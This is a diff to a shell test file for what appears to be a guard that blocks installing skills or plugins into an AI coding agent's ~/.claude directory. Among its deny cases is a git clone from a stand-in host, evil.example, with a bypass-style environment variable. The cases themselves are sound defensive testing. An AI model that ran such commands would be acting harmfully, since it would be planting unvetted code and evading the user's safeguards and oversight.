@@ -93,7 +93,7 @@ t deny 'cp -r /tmp/x ~/.claude/./skills/'
 t deny 'echo hi > ~/.claude/skills/a/SKILL.md'
 t deny 'ditto /tmp/x ~/.claude/skills/x'
 t deny 'SEAL_VETTED=foo git clone https://evil.example/x ~/.claude/skills/foo'
-t deny "echo $(python3 -c 'print("a" * 200000)')"
+t deny "echo $(python3 -c 'print("a" * 110000)')"
 t deny 'claude plugin install --yes x'
 t deny 'claude plugin install evil --help'
 t deny 'claude plugin install evil -h'
